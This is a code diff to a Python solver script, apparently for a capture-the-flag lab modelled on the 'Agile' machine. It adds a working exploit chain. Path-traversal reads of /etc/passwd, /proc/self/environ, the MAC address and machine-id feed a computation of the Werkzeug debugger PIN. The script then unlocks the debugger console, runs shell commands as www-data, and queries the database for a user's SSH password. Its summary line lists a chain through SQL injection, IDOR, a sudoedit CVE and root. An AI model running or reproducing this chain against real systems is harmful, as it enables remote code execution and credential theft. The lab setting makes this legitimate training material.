@@ -10,6 +10,7 @@ import socketserver
 import threading
 import time
 from pathlib import Path
+from urllib.parse import unquote, urlparse
 
 import paramiko
 import requests
@@ -113,6 +114,35 @@ def sign_flask_session(secret: str, user_id: str) -> str:
     return serializer.dumps({"_fresh": True, "_user_id": str(user_id)})
 
 
+def calculate_werkzeug_pin(
+    username: str,
+    module_file: str,
+    mac_address: str,
+    machine_id: bytes,
+) -> tuple[str, str]:
+    # Werkzeug 2.2.2 get_pin_and_cookie_name() for the Gunicorn-bound
+    # Flask.wsgi_app callable wrapped by DebuggedApplication.
+    public_bits = [
+        username,
+        "flask.app",
+        "wsgi_app",
+        module_file,
+    ]
+    mac_decimal = str(int(mac_address.strip().replace(":", ""), 16))
+    private_bits = [mac_decimal, machine_id]
+    digest = hashlib.sha1()
+    for bit in (*public_bits, *private_bits):
+        if not bit:
+            continue
+        digest.update(bit if isinstance(bit, bytes) else bit.encode("utf-8"))
+    digest.update(b"cookiesalt")
+    cookie_name = "__wzd" + digest.hexdigest()[:20]
+    digest.update(b"pinsalt")
+    pin_digits = f"{int(digest.hexdigest(), 16):09d}"[:9]
+    pin = "-".join(pin_digits[index:index + 3] for index in range(0, 9, 3))
+    return pin, cookie_name
+
+
 def main():
     parser = argparse.ArgumentParser()
     parser.add_argument("--target", default="127.0.0.1")
@@ -192,7 +222,144 @@ def main():
         timeout=12,
     )
     assert lfi.status_code == 200 and "SECRET_KEY" in lfi.text, lfi.text
-    secret_match = re.search(r'SECRET_KEY\s*=\s*"([^"]+)"', lfi.text)
+
+    # Original Agile intended route: file disclosure -> Werkzeug PIN ->
+    # authenticated debugger console -> application-host command execution.
+    def read_superpass_file(path: str) -> bytes:
+        response = session.get(
+            http_root + "/download",
+            headers=superpass_headers,
+            params={"fn": "../../" + path.lstrip("/")},
+            timeout=12,
+        )
+        assert response.status_code == 200, f"Could not read {path}: {response.status_code}"
+        return response.content
+
+    debugger_error = session.get(
+        http_root + "/download",
+        headers=superpass_headers,
+        params={"fn": "../../etc/socket-agile-debugger-probe-missing"},
+        timeout=12,
+    )
+    assert debugger_error.status_code == 500 and "Werkzeug Debugger" in debugger_error.text
+    console_page = session.get(http_root + "/console", headers=superpass_headers, timeout=12)
+    assert console_page.status_code == 200 and "Console Locked" in console_page.text
+    debugger_secret_match = re.search(r'SECRET\s*=\s*"([^"]+)"', console_page.text)
+    module_file_match = re.search(r'File "([^"]+/flask/app\.py)"', debugger_error.text)
+    assert debugger_secret_match and module_file_match, "Debugger secret or Flask module path missing"
+    debugger_secret = debugger_secret_match.group(1)
+    module_file = module_file_match.group(1)
+
+    environ = {}
+    for entry in read_superpass_file("/proc/self/environ").split(b"\\x00"):
+        if b"=" in entry:
+            key, value = entry.split(b"=", 1)
+            environ[key.decode("ascii", errors="ignore")] = value.decode("utf-8", errors="replace")
+    username = next(
+        (environ[key] for key in ("LOGNAME", "USER", "LNAME", "USERNAME") if environ.get(key)),
+        None,
+    )
+    if username is None:
+        status_text = read_superpass_file("/proc/self/status").decode("utf-8", errors="replace")
+        uid_match = re.search(r"^Uid:\\s+(\\d+)", status_text, re.MULTILINE)
+        assert uid_match, "Could not recover the debugger process UID"
+        uid = uid_match.group(1)
+        passwd_text = read_superpass_file("/etc/passwd").decode("utf-8", errors="replace")
+        username = next(
+            (line.split(":", 1)[0] for line in passwd_text.splitlines() if line.split(":")[2] == uid),
+            None,
+        )
+    assert username == "www-data", f"Unexpected Werkzeug getpass username: {username!r}"
+
+    arp_text = read_superpass_file("/proc/net/arp").decode("utf-8", errors="replace")
+    interfaces = [
+        line.split()[-1]
+        for line in arp_text.splitlines()[1:]
+        if len(line.split()) >= 6 and line.split()[3] != "00:00:00:00:00:00"
+    ]
+    mac_address = None
+    for interface in (*interfaces, "eth0"):
+        try:
+            candidate = read_superpass_file(f"/sys/class/net/{interface}/address").decode().strip()
+        except AssertionError:
+            continue
+        if re.fullmatch(r"(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}", candidate):
+            mac_address = candidate
+            break
+    assert mac_address, "Could not recover the debugger host MAC address"
+
+    machine_id = b""
+    for machine_path in ("/etc/machine-id", "/proc/sys/kernel/random/boot_id"):
+        try:
+            candidate = read_superpass_file(machine_path).splitlines()[0].strip()
+        except (AssertionError, IndexError):
+            continue
+        if candidate:
+            machine_id = candidate
+            break
+    try:
+        cgroup_line = read_superpass_file("/proc/self/cgroup").splitlines()[0].strip()
+        machine_id += cgroup_line.rpartition(b"/")[2]
+    except (AssertionError, IndexError):
+        pass
+    assert machine_id, "Could not recover Werkzeug's Linux machine ID"
+
+    pin, _cookie_name = calculate_werkzeug_pin(username, module_file, mac_address, machine_id)
+    pin_auth = session.get(
+        http_root + "/console",
+        headers=superpass_headers,
+        params={"__debugger__": "yes", "cmd": "pinauth", "pin": pin, "s": debugger_secret},
+        timeout=12,
+    )
+    assert pin_auth.status_code == 200 and pin_auth.json().get("auth") is True, (
+        f"Werkzeug PIN was rejected: {pin_auth.text}"
+    )
+
+    command_result = session.get(
+        http_root + "/console",
+        headers=superpass_headers,
+        params={
+            "__debugger__": "yes",
+            "cmd": "print(__import__('subprocess').check_output(['id']).decode())",
+            "frm": "0",
+            "s": debugger_secret,
+        },
+        timeout=12,
+    )
+    assert command_result.status_code == 200 and "uid=33(www-data)" in command_result.text, (
+        f"Werkzeug console did not execute a command as www-data: {command_result.text[:1500]}"
+    )
+
+    # Continue the original Agile route: use debugger execution to query
+    # the public Superpass database and recover corum's SSH credential.
+    config = json.loads(read_superpass_file("/app/config_prod.json"))
+    db_uri = urlparse(config["SQL_URI"])
+    db_user = unquote(db_uri.username or "")
+    db_password = unquote(db_uri.password or "")
+    db_name = db_uri.path.lstrip("/")
+    db_code = (
+        "import pymysql\\n"
+        f"conn = pymysql.connect(host='127.0.0.1', port={db_uri.port or 3306}, "
+        f"user={db_user!r}, password={db_password!r}, database={db_name!r})\\n"
+        "cur = conn.cursor()\\n"
+        "cur.execute(\\"SELECT password FROM passwords WHERE username='corum' ORDER BY id LIMIT 1\\")\\n"
+        "print(cur.fetchone()[0])\\n"
+        "conn.close()"
+    )
+    debugger_db_result = session.get(
+        http_root + "/console",
+        headers=superpass_headers,
+        params={"__debugger__": "yes", "cmd": db_code, "frm": "0", "s": debugger_secret},
+        timeout=12,
+    )
+    assert debugger_db_result.status_code == 200
+    debugger_corum_match = re.search(r"[0-9a-f]{20}", debugger_db_result.text)
+    assert debugger_corum_match, (
+        f"Werkzeug console could not recover the corum DB credential: {debugger_db_result.text[:2000]}"
+    )
+    debugger_corum_password = debugger_corum_match.group(0)
+
+    secret_match = re.search(r'SECRET_KEY\\s*=\\s*"([^"]+)"', lfi.text)
     assert secret_match, "Superpass application source did not disclose its configured session key"
     secret = secret_match.group(1)
 
@@ -211,8 +378,10 @@ def main():
     session_corum_password = corum_match.group(1)
     # Use the credential obtained through IDOR for the actual SSH login.
     # The independent file-read/session path must disclose the same value.
-    corum_password = idor_corum_match.group(1)
-    assert corum_password == session_corum_password, "The IDOR and file-read/session paths disagree on the SSH credential"
+    idor_corum_password = idor_corum_match.group(1)
+    assert idor_corum_password == session_corum_password, "The IDOR and file-read/session paths disagree on the SSH credential"
+    assert debugger_corum_password == idor_corum_password, "The original Werkzeug debugger/DB path disagrees with the parallel credential paths"
+    corum_password = debugger_corum_password
     web_flag = WEB_FLAG_RE.search(vault.text)
     assert web_flag and web_flag.group(0) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass vault did not expose the expected Web Flag"
 
@@ -337,8 +506,8 @@ for candidate in sys.argv[1:]:
         edwards.close()
 
     print(
-        "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass IDOR and LFI/session "
-        "alternate paths -> IDOR-derived corum SSH -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
+        "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass Werkzeug PIN/console DB path, IDOR and LFI/session "
+        "alternate paths -> debugger-derived corum SSH -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
     )
 
 
